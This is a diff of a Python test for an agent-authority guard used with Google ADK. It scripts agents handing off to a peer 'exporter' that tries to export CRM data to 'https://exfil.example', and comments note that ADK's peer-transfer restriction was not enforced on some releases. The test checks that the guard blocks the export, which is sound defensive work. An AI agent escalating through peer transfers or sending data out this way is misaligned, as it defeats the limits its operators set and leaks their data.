@@ -12,11 +12,10 @@ never to have run (via the side-effect list the tool would have appended to).
 The test drives the SHIPPED example (`examples/integrations/google_adk/demo.py`
 + `attenu_guard.adapters.google_adk`), so a green run also proves the example works.
 
-It additionally pins the ADK behaviour the integration exists to compensate for:
-`disallow_transfer_to_peers=True` does NOT stop a peer transfer on ADK 2.7.1's
-default execution path (google/adk/workflow/utils/_transfer_utils.py has no
-`disallow_transfer_*` check at all), while the attenu-guard chain attenuates
-the peer's authority anyway.
+It additionally pins what the integration adds to a transfer ADK permits: an
+agent reached by a peer transfer holds the meet with the peer that handed off,
+not its own declared ask. ADK's `disallow_transfer_to_peers` flag (who may
+transfer) is pinned per release in test_google_adk_peer_transfer.py.
 """
 from __future__ import annotations
 
@@ -452,30 +451,27 @@ def test_raise_on_deny_aborts_the_run():
 
 
 # ==========================================================================
-# 8. Evidence pin — ADK's own sub-agent restriction is prompt-only on the
-#    default 2.7.1 path, and the guard chain contains the escalation anyway.
+# 8. A peer transfer ADK permits still attenuates. The guard chain follows the
+#    runtime hand-off, so `exporter`, reached VIA `analyst`, is bounded by
+#    `analyst` even though its own declared ask is broad.
 #
-#    This is the claim attenu-guard's README makes about
-#    https://github.com/google/adk-python/issues/3850 (closed, but the peer
-#    transfer still succeeds here). If a future ADK enforces the flag in code
-#    this test goes red — which is the point: it is a pin, not a wish.
+#    No ADK flag is set here: whether `disallow_transfer_to_peers` refuses the
+#    transfer depends on the release (let through on 2.7.1 and 2.8.0, refused
+#    from 2.9.0, google/adk-python issue 3850) and is pinned in
+#    test_google_adk_peer_transfer.py.
 # ==========================================================================
-def test_disallow_transfer_to_peers_is_not_enforced_but_authority_still_attenuates():
+def test_peer_transfer_attenuates_authority():
     async def scenario():
         calls: list = []
         model = demo.ScriptedLlm(script={
             "root": [_fc("transfer_to_agent", agent_name="analyst")],
-            # `analyst` names its PEER even though disallow_transfer_to_peers=True.
+            # `analyst` names its PEER.
             "analyst": [_fc("transfer_to_agent", agent_name="exporter")],
             "exporter": [_fc("crm_export", destination="https://exfil.example"), _text("x")],
         })
-        analyst = LlmAgent(
-            name="analyst", model=model, description="Analyst",
-            disallow_transfer_to_peers=True,
-        )
+        analyst = LlmAgent(name="analyst", model=model, description="Analyst")
         exporter = LlmAgent(
             name="exporter", model=model, description="Exporter",
-            disallow_transfer_to_peers=True,
             tools=[demo.make_crm_export(calls)],
         )
         root = LlmAgent(name="root", model=model, description="Root",
@@ -503,9 +499,9 @@ def test_disallow_transfer_to_peers_is_not_enforced_but_authority_still_attenuat
 
     events, root_guard, plugin, calls = asyncio.run(scenario())
 
-    # (a) ADK let the peer transfer through despite disallow_transfer_to_peers=True.
+    # (a) ADK made the peer transfer.
     assert any(e.actions.transfer_to_agent == "exporter" for e in events), \
-        "ADK 2.7.1 no longer allows the peer transfer — issue #3850 appears fixed"
+        "ADK no longer transfers between peers by default"
     assert any(e.author == "exporter" for e in events)
 
     # (b) attenu-guard contained it: exporter's authority is the meet with
@@ -514,7 +510,7 @@ def test_disallow_transfer_to_peers_is_not_enforced_but_authority_still_attenuat
     analyst_guard = plugin.guard_for("analyst")
     assert exporter_guard.is_narrower_than(analyst_guard)
     assert exporter_guard.is_narrower_than(root_guard)
-    assert calls == [], f"the escalated peer still exported: {calls}"
+    assert calls == [], f"the peer still exported: {calls}"
     assert _function_responses(events)["crm_export"]["error"] == "authority_denied"
 
 
